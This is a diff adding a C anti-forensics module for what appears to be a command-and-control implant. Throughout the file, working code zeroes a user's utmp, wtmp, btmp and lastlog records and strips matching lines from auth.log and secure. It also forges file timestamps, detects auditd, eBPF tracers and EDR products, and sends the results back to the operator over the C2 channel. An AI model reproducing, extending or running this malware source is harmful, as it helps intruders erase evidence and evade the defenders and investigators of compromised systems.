@@ -1,0 +1,357 @@
+#include "mod_antiforensics.h"
+#include "c2_cmd.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#ifndef _WIN32
+
+#include <utmp.h>
+#include <pwd.h>
+#include <fcntl.h>
+#include <unistd.h>
+#include <dirent.h>
+#include <time.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+
+/* lastlog record layout matches glibc on 64-bit and 32-bit Linux */
+typedef struct {
+    long ll_time;    /* 8 bytes on 64-bit, 4 bytes on 32-bit — matches glibc time_t */
+    char ll_line[32];
+    char ll_host[256];
+} af_lastlog_t;
+
+/* zero matching records (by ut_user) in-place inside a utmp-format file */
+static int af_zero_utmp_entries(const char *path, const char *username) {
+    int fd = open(path, O_RDWR);
+    if (fd < 0) return -1;
+
+    struct utmp ent;
+    int count = 0;
+    off_t pos;
+
+    while (1) {
+        pos = lseek(fd, 0, SEEK_CUR);
+        if (read(fd, &ent, sizeof(ent)) != (ssize_t)sizeof(ent)) break;
+        if (strncmp(ent.ut_user, username, UT_NAMESIZE) == 0) {
+            lseek(fd, pos, SEEK_SET);
+            memset(&ent, 0, sizeof(ent));
+            write(fd, &ent, sizeof(ent));
+            count++;
+        }
+    }
+    close(fd);
+    return count;
+}
+
+/* zero /var/log/lastlog entry for the given username (by UID offset) */
+static int af_zero_lastlog(const char *username) {
+    struct passwd *pw = getpwnam(username);
+    if (!pw) return -1;
+
+    int fd = open("/var/log/lastlog", O_RDWR);
+    if (fd < 0) return -1;
+
+    af_lastlog_t ll;
+    memset(&ll, 0, sizeof(ll));
+
+    off_t offset = (off_t)pw->pw_uid * (off_t)sizeof(ll);
+    if (lseek(fd, offset, SEEK_SET) != offset) { close(fd); return -1; }
+    write(fd, &ll, sizeof(ll));
+    close(fd);
+    return 0;
+}
+
+/* remove lines containing `pattern` from a text log file; returns lines removed */
+static int af_clean_authlog(const char *path, const char *pattern) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return -1;
+
+    off_t fsz = lseek(fd, 0, SEEK_END);
+    lseek(fd, 0, SEEK_SET);
+    if (fsz <= 0 || fsz > 64L * 1024 * 1024) { close(fd); return -1; }
+
+    char *buf = (char *)malloc((size_t)fsz + 1);
+    if (!buf) { close(fd); return -1; }
+
+    ssize_t nr = read(fd, buf, (size_t)fsz);
+    close(fd);
+    if (nr <= 0) { free(buf); return -1; }
+    buf[nr] = '\0';
+
+    char *out = (char *)malloc((size_t)nr + 1);
+    if (!out) { free(buf); return -1; }
+
+    int outlen = 0, removed = 0;
+    int patlen = (int)strlen(pattern);
+    char *cur = buf, *end = buf + nr;
+
+    while (cur < end) {
+        char *nl = (char *)memchr(cur, '\n', end - cur);
+        int linelen = nl ? (int)(nl - cur + 1) : (int)(end - cur);
+
+        /* scan for pattern within this line */
+        int match = 0;
+        if (patlen > 0 && linelen >= patlen) {
+            for (int i = 0; i <= linelen - patlen && !match; i++)
+                if (memcmp(cur + i, pattern, (size_t)patlen) == 0) match = 1;
+        }
+
+        if (!match) {
+            memcpy(out + outlen, cur, linelen);
+            outlen += linelen;
+        } else {
+            removed++;
+        }
+
+        cur += linelen;
+        if (!nl) break;
+    }
+
+    free(buf);
+
+    int wfd = open(path, O_WRONLY | O_TRUNC);
+    if (wfd < 0) { free(out); return -1; }
+    if (outlen > 0) write(wfd, out, outlen);
+    close(wfd);
+    free(out);
+    return removed;
+}
+
+/* set atime and mtime of path to the given unix timestamp */
+static int af_timestomp(const char *path, long sec) {
+    struct timespec times[2];
+    times[0].tv_sec  = (time_t)sec;
+    times[0].tv_nsec = 0;
+    times[1].tv_sec  = (time_t)sec;
+    times[1].tv_nsec = 0;
+    return utimensat(AT_FDCWD, path, times, 0);
+}
+
+/* copy atime and mtime from ref_path to path */
+static int af_timestomp_match(const char *path, const char *ref_path) {
+    struct stat st;
+    if (stat(ref_path, &st) != 0) return -1;
+    struct timespec times[2];
+    times[0] = st.st_atim;
+    times[1] = st.st_mtim;
+    return utimensat(AT_FDCWD, path, times, 0);
+}
+
+{% if mod.auto_clean_on_exit | default(false) %}
+static int g_af_auto_clean = 1;
+{% else %}
+static int g_af_auto_clean = 0;
+{% endif %}
+
+static void af_do_clean_all(const char *username) {
+    af_zero_utmp_entries("/var/run/utmp", username);
+    af_zero_utmp_entries("/var/log/wtmp",  username);
+    af_zero_utmp_entries("/var/log/btmp",  username);
+    af_zero_lastlog(username);
+}
+
+/* ── host tracing check (P1 #16) ──
+ * Report kernel-level tracing that can record our syscalls, so the operator
+ * knows whether the host is instrumented before running noisy modules.
+ */
+static int af_proc_named(const char *needle) {
+    DIR *d = opendir("/proc");
+    struct dirent *e;
+    int hit = 0;
+    if (!d) return 0;
+    while ((e = readdir(d)) != NULL) {
+        char p[64], comm[64];
+        FILE *f;
+        size_t n;
+        if (e->d_name[0] < '0' || e->d_name[0] > '9') continue;
+        snprintf(p, sizeof(p), "/proc/%s/comm", e->d_name);
+        f = fopen(p, "r");
+        if (!f) continue;
+        if (!fgets(comm, sizeof(comm), f)) { fclose(f); continue; }
+        fclose(f);
+        n = strlen(comm);
+        if (n && comm[n - 1] == '\n') comm[n - 1] = '\0';
+        if (strstr(comm, needle)) { hit = 1; break; }
+    }
+    closedir(d);
+    return hit;
+}
+
+static int af_file_has_text(const char *path) {
+    FILE *f = fopen(path, "r");
+    char buf[256];
+    int n;
+    if (!f) return 0;
+    n = (int)fread(buf, 1, sizeof(buf) - 1, f);
+    fclose(f);
+    buf[n > 0 ? n : 0] = '\0';
+    while (n > 0 && (buf[n - 1] == '\n' || buf[n - 1] == ' ')) buf[--n] = '\0';
+    return n > 0;
+}
+
+/* True when the directory has at least one real entry. Used for /sys/fs/bpf:
+   the directory always exists, only a loaded program (bpftrace, tetragon,
+   cilium, ...) puts anything inside it. */
+static int af_dir_nonempty(const char *path) {
+    DIR *d = opendir(path);
+    struct dirent *e;
+    int hit = 0;
+    if (!d) return 0;
+    while ((e = readdir(d)) != NULL) {
+        if (strcmp(e->d_name, ".") == 0 || strcmp(e->d_name, "..") == 0) continue;
+        hit = 1;
+        break;
+    }
+    closedir(d);
+    return hit;
+}
+
+static void af_edr_report(void) {
+    char resp[512];
+    int auditd = af_proc_named("auditd");
+    int preload = af_file_has_text("/etc/ld.so.preload");
+    int edr = af_proc_named("falcon") || af_proc_named("sentinel") ||
+              af_proc_named("cylance") || af_proc_named("osqueryd") ||
+              af_proc_named("wazuh") || af_proc_named("tetragon") ||
+              af_proc_named("falco");
+    /* Existence of /proc/sys/kernel/unprivileged_bpf_disabled proves nothing:
+       stock kernels ship it. An eBPF monitor shows as a loaded program (an
+       entry under /sys/fs/bpf) or as a known tracer process. */
+    int bpf_on = af_dir_nonempty("/sys/fs/bpf") ||
+                 af_proc_named("bpftrace") || af_proc_named("tracee") ||
+                 af_proc_named("execsnoop") || af_proc_named("tetragon");
+    snprintf(resp, sizeof(resp),
+             "{\"auditd\":%s,\"bpf\":%s,\"ld_preload\":%s,\"edr\":%s,\"yama\":%s}",
+             auditd ? "true" : "false", bpf_on ? "true" : "false",
+             preload ? "true" : "false", edr ? "true" : "false",
+             (access("/proc/sys/kernel/yama/ptrace_scope", F_OK) == 0) ? "true" : "false");
+    c2_exfil("AF_EDR", resp, (int)strlen(resp));
+}
+
+#endif /* !_WIN32 */
+
+int mod_antiforensics_init(void) { return 0; }
+
+void mod_antiforensics_cleanup(void) {
+#ifndef _WIN32
+    if (!g_af_auto_clean) return;
+    struct passwd *pw = getpwuid(getuid());
+    if (pw) af_do_clean_all(pw->pw_name);
+#endif
+}
+
+int mod_antiforensics_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
+
+/* Run one anti-forensics sub-command ("check:edr", "clean:all", ...).
+   Kept separate from mod_antiforensics_trigger so the "proc" dispatcher can
+   pass the sub-command it already parsed. */
+void mod_antiforensics_run(const char *arg) {
+#ifndef _WIN32
+    if (!arg || !arg[0]) return;
+
+    char resp[384];
+
+    if (strncmp(arg, "check:edr", 9) == 0) {
+        af_edr_report();
+        return;
+    }
+
+    if (strncmp(arg, "clean:utmp:", 11) == 0) {
+        int n = af_zero_utmp_entries("/var/run/utmp", arg + 11);
+        snprintf(resp, sizeof(resp), "AF_DONE:clean_utmp:%d", n < 0 ? 0 : n);
+
+    } else if (strncmp(arg, "clean:wtmp:", 11) == 0) {
+        int n = af_zero_utmp_entries("/var/log/wtmp", arg + 11);
+        snprintf(resp, sizeof(resp), "AF_DONE:clean_wtmp:%d", n < 0 ? 0 : n);
+
+    } else if (strncmp(arg, "clean:btmp:", 11) == 0) {
+        int n = af_zero_utmp_entries("/var/log/btmp", arg + 11);
+        snprintf(resp, sizeof(resp), "AF_DONE:clean_btmp:%d", n < 0 ? 0 : n);
+
+    } else if (strncmp(arg, "clean:lastlog:", 14) == 0) {
+        int r = af_zero_lastlog(arg + 14);
+        snprintf(resp, sizeof(resp), r == 0 ? "AF_DONE:clean_lastlog:ok" : "AF_FAIL:clean_lastlog");
+
+    } else if (strncmp(arg, "clean:auth:", 11) == 0) {
+        /* clean both Debian and RHEL log paths */
+        int n1 = af_clean_authlog("/var/log/auth.log", arg + 11);
+        int n2 = af_clean_authlog("/var/log/secure",   arg + 11);
+        snprintf(resp, sizeof(resp), "AF_DONE:clean_auth:%d+%d_lines",
+                 n1 < 0 ? 0 : n1, n2 < 0 ? 0 : n2);
+
+    } else if (strcmp(arg, "clean:all") == 0) {
+        struct passwd *pw = getpwuid(getuid());
+        if (pw) {
+            af_do_clean_all(pw->pw_name);
+            snprintf(resp, sizeof(resp), "AF_DONE:clean_all:user=%s", pw->pw_name);
+        } else {
+            snprintf(resp, sizeof(resp), "AF_FAIL:clean_all:no_user");
+        }
+
+    } else if (strncmp(arg, "timestomp:", 10) == 0) {
+        /* arg = timestomp:<path>:<unix_sec>
+           use strrchr so paths with colons still work */
+        const char *rest = arg + 10;
+        const char *sep = strrchr(rest, ':');
+        if (sep && sep > rest) {
+            long sec = atol(sep + 1);
+            int plen = (int)(sep - rest);
+            char path[512];
+            if (plen > 0 && plen < (int)sizeof(path)) {
+                memcpy(path, rest, plen);
+                path[plen] = '\0';
+                int r = af_timestomp(path, sec);
+                snprintf(resp, sizeof(resp), r == 0 ? "AF_DONE:timestomp:ok" : "AF_FAIL:timestomp");
+            } else {
+                snprintf(resp, sizeof(resp), "AF_FAIL:timestomp:path_too_long");
+            }
+        } else {
+            snprintf(resp, sizeof(resp), "AF_FAIL:timestomp:bad_arg");
+        }
+
+    } else if (strncmp(arg, "timestomp_match:", 16) == 0) {
+        /* arg = timestomp_match:<target_path>:<ref_path> */
+        const char *rest = arg + 16;
+        const char *sep  = strchr(rest, ':');
+        if (sep) {
+            char tgt[512], ref[512];
+            int tlen = (int)(sep - rest);
+            if (tlen > 0 && tlen < (int)sizeof(tgt) && strlen(sep + 1) < sizeof(ref)) {
+                memcpy(tgt, rest, tlen); tgt[tlen] = '\0';
+                strncpy(ref, sep + 1, sizeof(ref) - 1); ref[sizeof(ref) - 1] = '\0';
+                int r = af_timestomp_match(tgt, ref);
+                snprintf(resp, sizeof(resp),
+                         r == 0 ? "AF_DONE:timestomp_match:ok" : "AF_FAIL:timestomp_match");
+            } else {
+                snprintf(resp, sizeof(resp), "AF_FAIL:timestomp_match:path_too_long");
+            }
+        } else {
+            snprintf(resp, sizeof(resp), "AF_FAIL:timestomp_match:bad_arg");
+        }
+
+    } else if (strcmp(arg, "status") == 0) {
+        snprintf(resp, sizeof(resp), "AF_STATUS:auto_clean=%d", g_af_auto_clean);
+
+    } else {
+        snprintf(resp, sizeof(resp), "AF_FAIL:unknown:%s", arg);
+    }
+
+    c2_exfil("AF", resp, (int)strlen(resp));
+#else
+    (void)arg;
+#endif
+}
+
+void mod_antiforensics_trigger(const char *host, int port) {
+    (void)host; (void)port;
+#ifndef _WIN32
+    mod_antiforensics_run(c2_cmd_get_arg());
+#endif
+}
